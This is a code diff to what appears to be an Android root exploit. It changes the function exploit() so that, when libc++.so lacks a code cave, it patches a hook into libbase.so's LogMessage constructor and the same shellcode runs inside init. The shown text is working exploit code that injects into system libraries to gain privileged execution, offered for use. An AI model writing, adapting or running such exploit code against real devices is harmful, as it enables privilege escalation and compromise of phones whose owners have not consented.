@@ -588,7 +588,28 @@ static int exploit(void) {
     if (patch_hook("/system/lib64/libc++.so",
                    "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
                    libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
-                   &g_libcxx_r)) goto done;
+                   &g_libcxx_r)) {
+        /* libc++.so has no code cave on this device (common on MTK firmwares
+         * where the tail-page slack is too small).  Fall back to libbase.so
+         * LogMessage constructor — it fires in init just as frequently and
+         * the same shellcode works unchanged.  Mirrors mitschud v1.18 / DFRoot PR#185. */
+        printf("libc++.so has no code cave, trying libbase.so fallback\n");
+        static const char * const kLibbaseCandidates[] = {
+            "/system/lib64/libbase.so",
+            "/apex/com.android.runtime/lib64/bionic/libbase.so",
+            NULL,
+        };
+        int fb_rc = 1;
+        for (int i = 0; kLibbaseCandidates[i] && fb_rc; i++) {
+            if (access(kLibbaseCandidates[i], F_OK) != 0) continue;
+            printf("libbase.so candidate: %s\n", kLibbaseCandidates[i]);
+            fb_rc = patch_hook(kLibbaseCandidates[i],
+                               "_ZN7android4base10LogMessageC1EPKcjNS0_11LogSeverityES3_i",
+                               libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
+                               &g_libcxx_r);
+        }
+        if (fb_rc) goto done;
+    }
 
     rc = 2;
     usleep(500000);
